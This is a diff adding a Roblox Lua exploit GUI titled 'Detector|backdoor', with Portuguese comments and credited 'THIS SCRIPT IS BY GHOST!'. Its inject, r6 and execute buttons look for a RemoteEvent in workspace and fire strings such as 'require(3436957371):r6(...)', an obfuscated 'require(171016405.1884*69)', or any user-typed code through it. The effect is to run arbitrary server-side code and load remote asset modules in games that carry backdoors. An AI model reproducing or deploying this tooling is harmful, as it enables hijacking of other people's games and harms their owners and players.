@@ -1,0 +1,427 @@
+--[=[
+ d888b  db    db d888888b      .d888b.      db      db    db  .d8b.  
+88' Y8b 88    88   `88'        VP  `8D      88      88    88 d8' `8b 
+88      88    88    88            odD'      88      88    88 88ooo88 
+88  ooo 88    88    88          .88'        88      88    88 88~~~88 
+88. ~8~ 88b  d88   .88.        j88.         88booo. 88b  d88 88   88    @uniquadev
+ Y888P  ~Y8888P' Y888888P      888888D      Y88888P ~Y8888P' YP   YP  CONVERTER 
+
+designed using localmaze gui creator
+]=]
+
+-- Instances: 24 | Scripts: 5 | Modules: 0 | Tags: 1
+local CollectionService = game:GetService("CollectionService");
+local G2L = {};
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui
+G2L["ScreenGui_1"] = Instance.new("ScreenGui", game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui"));
+G2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+
+-- Tags
+CollectionService:AddTag(G2L["ScreenGui_1"], [[main]]);
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame
+G2L["Frame_2"] = Instance.new("Frame", G2L["ScreenGui_1"]);
+G2L["Frame_2"]["BorderSizePixel"] = 0;
+G2L["Frame_2"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["Frame_2"]["Size"] = UDim2.new(0, 254, 0, 20);
+G2L["Frame_2"]["Position"] = UDim2.new(0, 255, 0, 37);
+G2L["Frame_2"]["BackgroundTransparency"] = 1;
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.UIDragDetector
+G2L["UIDragDetector_3"] = Instance.new("UIDragDetector", G2L["Frame_2"]);
+G2L["UIDragDetector_3"]["DragUDim2"] = UDim2.new(0, 64, 0, 19);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.TextLabel
+G2L["TextLabel_4"] = Instance.new("TextLabel", G2L["Frame_2"]);
+G2L["TextLabel_4"]["BorderSizePixel"] = 0;
+G2L["TextLabel_4"]["TextSize"] = 18;
+G2L["TextLabel_4"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["TextLabel_4"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["TextLabel_4"]["TextColor3"] = Color3.fromRGB(72, 75, 91);
+G2L["TextLabel_4"]["BackgroundTransparency"] = 1;
+G2L["TextLabel_4"]["Size"] = UDim2.new(0, 150, 0, 18);
+G2L["TextLabel_4"]["BorderColor3"] = Color3.fromRGB(83, 128, 161);
+G2L["TextLabel_4"]["Text"] = [[Detector|backdoor]];
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame
+G2L["Frame_5"] = Instance.new("Frame", G2L["Frame_2"]);
+G2L["Frame_5"]["BorderSizePixel"] = 0;
+G2L["Frame_5"]["BackgroundColor3"] = Color3.fromRGB(210, 223, 255);
+G2L["Frame_5"]["Size"] = UDim2.new(0, 250, 0, 154);
+G2L["Frame_5"]["Position"] = UDim2.new(0, 0, 0, 22);
+G2L["Frame_5"]["BackgroundTransparency"] = 0.5;
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.adicional  Button
+G2L["adicional  Button_6"] = Instance.new("TextButton", G2L["Frame_5"]);
+G2L["adicional  Button_6"]["BorderSizePixel"] = 0;
+G2L["adicional  Button_6"]["TextSize"] = 18;
+G2L["adicional  Button_6"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["adicional  Button_6"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["adicional  Button_6"]["BackgroundTransparency"] = 0.8;
+G2L["adicional  Button_6"]["Size"] = UDim2.new(0, 64, 0, 16);
+G2L["adicional  Button_6"]["Text"] = [[r6]];
+G2L["adicional  Button_6"]["Name"] = [[adicional  Button]];
+G2L["adicional  Button_6"]["Position"] = UDim2.new(0, 12, 0, 110);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.adicional  Button.UICorner
+G2L["UICorner_7"] = Instance.new("UICorner", G2L["adicional  Button_6"]);
+G2L["UICorner_7"]["CornerRadius"] = UDim.new(0, 4);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.adicional  Button.LocalScript
+G2L["LocalScript_8"] = Instance.new("LocalScript", G2L["adicional  Button_6"]);
+
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.inject button
+G2L["inject button_9"] = Instance.new("TextButton", G2L["Frame_5"]);
+G2L["inject button_9"]["BorderSizePixel"] = 0;
+G2L["inject button_9"]["TextSize"] = 18;
+G2L["inject button_9"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["inject button_9"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["inject button_9"]["BackgroundTransparency"] = 0.8;
+G2L["inject button_9"]["Size"] = UDim2.new(0, 64, 0, 16);
+G2L["inject button_9"]["Text"] = [[inject]];
+G2L["inject button_9"]["Name"] = [[inject button]];
+G2L["inject button_9"]["Position"] = UDim2.new(0, 174, 0, 130);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.inject button.UICorner
+G2L["UICorner_a"] = Instance.new("UICorner", G2L["inject button_9"]);
+G2L["UICorner_a"]["CornerRadius"] = UDim.new(0, 4);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.inject button.LocalScript
+G2L["LocalScript_b"] = Instance.new("LocalScript", G2L["inject button_9"]);
+
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.UICorner
+G2L["UICorner_c"] = Instance.new("UICorner", G2L["Frame_5"]);
+G2L["UICorner_c"]["CornerRadius"] = UDim.new(0, 5);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame2
+G2L["Frame2_d"] = Instance.new("Frame", G2L["Frame_5"]);
+G2L["Frame2_d"]["BorderSizePixel"] = 0;
+G2L["Frame2_d"]["BackgroundColor3"] = Color3.fromRGB(210, 223, 255);
+G2L["Frame2_d"]["Size"] = UDim2.new(0, 6, 0, 92);
+G2L["Frame2_d"]["Position"] = UDim2.new(0, 256, 0, 18);
+G2L["Frame2_d"]["Name"] = [[Frame2]];
+G2L["Frame2_d"]["BackgroundTransparency"] = 0.5;
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame2.UICorner
+G2L["UICorner_e"] = Instance.new("UICorner", G2L["Frame2_d"]);
+G2L["UICorner_e"]["CornerRadius"] = UDim.new(0, 5);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.animation
+G2L["animation_f"] = Instance.new("LocalScript", G2L["Frame_5"]);
+G2L["animation_f"]["Name"] = [[animation]];
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.TextLabel
+G2L["TextLabel_10"] = Instance.new("TextLabel", G2L["Frame_5"]);
+G2L["TextLabel_10"]["BorderSizePixel"] = 0;
+G2L["TextLabel_10"]["TextSize"] = 14;
+G2L["TextLabel_10"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["TextLabel_10"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["TextLabel_10"]["TextColor3"] = Color3.fromRGB(199, 199, 199);
+G2L["TextLabel_10"]["BackgroundTransparency"] = 1;
+G2L["TextLabel_10"]["Size"] = UDim2.new(0, 92, 0, 22);
+G2L["TextLabel_10"]["Text"] = [[players]];
+G2L["TextLabel_10"]["Position"] = UDim2.new(0, 4, 0, 152);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.TextLabel.LocalScript
+G2L["LocalScript_11"] = Instance.new("LocalScript", G2L["TextLabel_10"]);
+
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Box Of require
+G2L["Box Of require_12"] = Instance.new("TextBox", G2L["Frame_5"]);
+G2L["Box Of require_12"]["CursorPosition"] = -1;
+G2L["Box Of require_12"]["Name"] = [[Box Of require]];
+G2L["Box Of require_12"]["PlaceholderColor3"] = Color3.fromRGB(82, 105, 87);
+G2L["Box Of require_12"]["BorderSizePixel"] = 0;
+G2L["Box Of require_12"]["TextStrokeColor3"] = Color3.fromRGB(114, 103, 129);
+G2L["Box Of require_12"]["TextSize"] = 18;
+G2L["Box Of require_12"]["TextColor3"] = Color3.fromRGB(41, 44, 54);
+G2L["Box Of require_12"]["BackgroundColor3"] = Color3.fromRGB(213, 235, 255);
+G2L["Box Of require_12"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["Box Of require_12"]["PlaceholderText"] = [[require(999999)]];
+G2L["Box Of require_12"]["Size"] = UDim2.new(0, 232, 0, 92);
+G2L["Box Of require_12"]["Position"] = UDim2.new(0, 12, 0, 6);
+G2L["Box Of require_12"]["Text"] = [[]];
+G2L["Box Of require_12"]["BackgroundTransparency"] = 0.4;
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Box Of require.UICorner
+G2L["UICorner_13"] = Instance.new("UICorner", G2L["Box Of require_12"]);
+
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame
+G2L["Frame_14"] = Instance.new("Frame", G2L["Frame_5"]);
+G2L["Frame_14"]["BorderSizePixel"] = 0;
+G2L["Frame_14"]["BackgroundColor3"] = Color3.fromRGB(67, 67, 64);
+G2L["Frame_14"]["Size"] = UDim2.new(0, 250, 0, 16);
+G2L["Frame_14"]["Position"] = UDim2.new(0, 0, 0, -20);
+G2L["Frame_14"]["BackgroundTransparency"] = 0.5;
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame.UICorner
+G2L["UICorner_15"] = Instance.new("UICorner", G2L["Frame_14"]);
+G2L["UICorner_15"]["CornerRadius"] = UDim.new(0, 5);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame.execute
+G2L["execute_16"] = Instance.new("TextButton", G2L["Frame_14"]);
+G2L["execute_16"]["BorderSizePixel"] = 0;
+G2L["execute_16"]["TextSize"] = 18;
+G2L["execute_16"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["execute_16"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["execute_16"]["BackgroundTransparency"] = 0.8;
+G2L["execute_16"]["Size"] = UDim2.new(0, 64, 0, 16);
+G2L["execute_16"]["Text"] = [[execute]];
+G2L["execute_16"]["Name"] = [[execute]];
+G2L["execute_16"]["Position"] = UDim2.new(0, 174, 0, 130);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame.execute.UICorner
+G2L["UICorner_17"] = Instance.new("UICorner", G2L["execute_16"]);
+G2L["UICorner_17"]["CornerRadius"] = UDim.new(0, 4);
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame.execute.LocalScript
+G2L["LocalScript_18"] = Instance.new("LocalScript", G2L["execute_16"]);
+
+
+
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.adicional  Button.LocalScript
+local function C_8()
+	local script = G2L["LocalScript_8"];
+	-- LocalScript dentro do botão "Execute"	
+	local button = script.Parent	
+	
+	button.MouseButton1Click:Connect(function()	
+	    local playerName = game.Players.LocalPlayer.Name	
+	
+	    local args = {	
+	        [1] = string.format('require(3436957371):r6("%s")', playerName)	
+	    }	
+	
+	    local remote = workspace:FindFirstChild("RemoteEvent")	
+	    if remote and remote:IsA("RemoteEvent") then	
+	        remote:FireServer(unpack(args))	
+	    end	
+	end)	
+end;
+task.spawn(C_8);
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.inject button.LocalScript
+local function C_b()
+	local script = G2L["LocalScript_b"];
+	-- LocalScript dentro do TextButton	
+	local button = script.Parent	
+	
+	button.MouseButton1Click:Connect(function()	
+	    local remote = workspace:FindFirstChild("RemoteEvent")	
+	
+	    if remote and remote:IsA("RemoteEvent") then	
+	        -- Primeiro args	
+	        local args1 = {	
+	            [1] = "require(171016405.1884*69)"	
+	        }	
+	        remote:FireServer(unpack(args1))	
+	        	
+	        -- Segundo args	
+	        local args2 = {	
+	            [1] = "a=Instance.new('Model',workspace)a.Name='lDRknWmNOULhxnzA'"	
+	        }	
+	        remote:FireServer(unpack(args2))	
+	        	
+	        -- Notificação nativa do Roblox	
+	        game:GetService("StarterGui"):SetCore("SendNotification", {	
+	            Title = "Inject",	
+	            Text = "Backdoor encontrado sucesso!",	
+	            Duration = 5,	
+	            Button1 = "Ok"	
+	        })	
+	    else	
+	        game:GetService("StarterGui"):SetCore("SendNotification", {	
+	            Title = "Inject",	
+	            Text = "Backdoor não encontrado!",	
+	            Duration = 5,	
+	            Button1 = "Ok"	
+	        })	
+	    end	
+	end)	
+end;
+task.spawn(C_b);
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.animation
+local function C_f()
+	local script = G2L["animation_f"];
+	-- Serviços	
+	local Players = game:GetService("Players")	
+	local TweenService = game:GetService("TweenService")	
+	local CollectionService = game:GetService("CollectionService")	
+	
+	local LocalPlayer = Players.LocalPlayer	
+	local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")	
+	
+	local G2L = {}	
+	
+	-- Cria ScreenGui	
+	G2L["ScreenGui_1"] = Instance.new("ScreenGui", PlayerGui)	
+	G2L["ScreenGui_1"].ZIndexBehavior = Enum.ZIndexBehavior.Sibling	
+	CollectionService:AddTag(G2L["ScreenGui_1"], "main")	
+	
+	-- Frame principal (centralizado)	
+	G2L["Frame_2"] = Instance.new("Frame", G2L["ScreenGui_1"])	
+	G2L["Frame_2"].BorderSizePixel = 0	
+	G2L["Frame_2"].BackgroundColor3 = Color3.fromRGB(255, 255, 255)	
+	G2L["Frame_2"].Size = UDim2.new(0, 264, 0, 160)	
+	G2L["Frame_2"].AnchorPoint = Vector2.new(0.5, 0.5)	
+	G2L["Frame_2"].Position = UDim2.new(0.5, 0, 0.5, 0) -- centro da tela	
+	G2L["Frame_2"].BackgroundTransparency = 0.5	
+	Instance.new("UICorner", G2L["Frame_2"])	
+	
+	-- Labels	
+	local title = Instance.new("TextLabel", G2L["Frame_2"])	
+	title.BorderSizePixel = 0	
+	title.TextSize = 24	
+	title.BackgroundTransparency = 1	
+	title.TextColor3 = Color3.fromRGB(0, 0, 0)	
+	title.Size = UDim2.new(0, 158, 0, 68)	
+	title.Position = UDim2.new(0, 46, 0, 22)	
+	title.Text = "Welcome"	
+	title.FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold)	
+	
+	local msg = Instance.new("TextLabel", G2L["Frame_2"])	
+	msg.BorderSizePixel = 0	
+	msg.TextSize = 12	
+	msg.BackgroundTransparency = 1	
+	msg.TextColor3 = Color3.fromRGB(0, 0, 0)	
+	msg.Size = UDim2.new(0, 200, 0, 36)	
+	msg.Position = UDim2.new(0, 30, 0, 56)	
+	msg.Text = "We thank you for executing this code"	
+	msg.FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold)	
+	
+	local credit = Instance.new("TextLabel", G2L["Frame_2"])	
+	credit.BorderSizePixel = 0	
+	credit.TextSize = 11	
+	credit.BackgroundTransparency = 1	
+	credit.TextColor3 = Color3.fromRGB(0, 0, 0)	
+	credit.Size = UDim2.new(0, 200, 0, 36)	
+	credit.Position = UDim2.new(0, 30, 0, 130)	
+	credit.Text = "THIS SCRIPT IS BY GHOST!"	
+	credit.FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold)	
+	
+	-- Frame interno	
+	local inner = Instance.new("Frame", G2L["Frame_2"])	
+	inner.BorderSizePixel = 0	
+	inner.BackgroundColor3 = Color3.fromRGB(98, 98, 98)	
+	inner.Size = UDim2.new(0, 248, 0, 152)	
+	inner.Position = UDim2.new(0, 8, 0, 6)	
+	inner.BackgroundTransparency = 0.5	
+	Instance.new("UICorner", inner)	
+	
+	-- 🔥 Animação de entrada	
+	G2L["Frame_2"].Size = UDim2.new(0, 0, 0, 0) -- começa pequeno	
+	local tweenIn = TweenService:Create(G2L["Frame_2"], TweenInfo.new(0.6, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {	
+	    Size = UDim2.new(0, 264, 0, 160)	
+	})	
+	tweenIn:Play()	
+	
+	-- 🔥 Animação de saída (após 3s)	
+	task.delay(3, function()	
+	    local tweenOut = TweenService:Create(G2L["Frame_2"], TweenInfo.new(0.5, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {	
+	        Size = UDim2.new(0, 0, 0, 0)	
+	    })	
+	    tweenOut:Play()	
+	    tweenOut.Completed:Wait()	
+	    G2L["ScreenGui_1"]:Destroy()	
+	end)	
+	
+	return G2L["ScreenGui_1"], require	
+end;
+task.spawn(C_f);
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.TextLabel.LocalScript
+local function C_11()
+	local script = G2L["LocalScript_11"];
+	-- LocalScript dentro do TextLabel	
+	local textLabel = script.Parent	
+	local Players = game:GetService("Players")	
+	
+	-- Função para atualizar o TextLabel	
+	local function atualizarJogadores()	
+	    textLabel.Text = "Players: " .. #Players:GetPlayers()	
+	end	
+	
+	-- Atualiza inicialmente	
+	atualizarJogadores()	
+	
+	-- Atualiza sempre que um jogador entra ou sai	
+	Players.PlayerAdded:Connect(atualizarJogadores)	
+	Players.PlayerRemoving:Connect(atualizarJogadores)	
+	
+	-- Atualização contínua a cada 1 segundo (opcional para garantir sincronização)	
+	while true do	
+	    wait(0.2)	
+	    atualizarJogadores()	
+	end	
+end;
+task.spawn(C_11);
+-- Players.kit_cynALT.PlayerGui.ScreenGui.Frame.Frame.Frame.execute.LocalScript
+local function C_18()
+	local script = G2L["LocalScript_18"];
+	-- LocalScript dentro do botão "execute"	
+	local button = script.Parent	
+	local textBox = button.Parent.Parent:WaitForChild("Box Of require")	
+	
+	button.MouseButton1Click:Connect(function()	
+	    local texto = textBox.Text	
+	    local playerName = game.Players.LocalPlayer.Name	
+	    local comando	
+	    local numero = tonumber(texto)	
+	
+	    if numero then	
+	        -- Se o texto for um número, envia como require(numero).load(player)	
+	        comando = string.format('require(%s).load("%s")', numero, playerName)	
+	    else	
+	        -- Senão, envia como texto normal	
+	        comando = texto	
+	    end	
+	
+	    print("Comando gerado: " .. comando)	
+	
+	    local args = {[1] = comando}	
+	    local remote = workspace:FindFirstChild("RemoteEvent")	
+	
+	    if remote and remote:IsA("RemoteEvent") then	
+	        remote:FireServer(unpack(args))	
+	
+	        game:GetService("StarterGui"):SetCore("SendNotification", {	
+	            Title = "Executado",	
+	            Text = "Comando enviado: " .. comando,	
+	            Duration = 5	
+	        })	
+	    else	
+	        game:GetService("StarterGui"):SetCore("SendNotification", {	
+	            Title = "Erro",	
+	            Text = "RemoteEvent não encontrado!",	
+	            Duration = 5	
+	        })	
+	    end	
+	end)	
+end;
+task.spawn(C_18);
+
+return G2L["ScreenGui_1"], require;
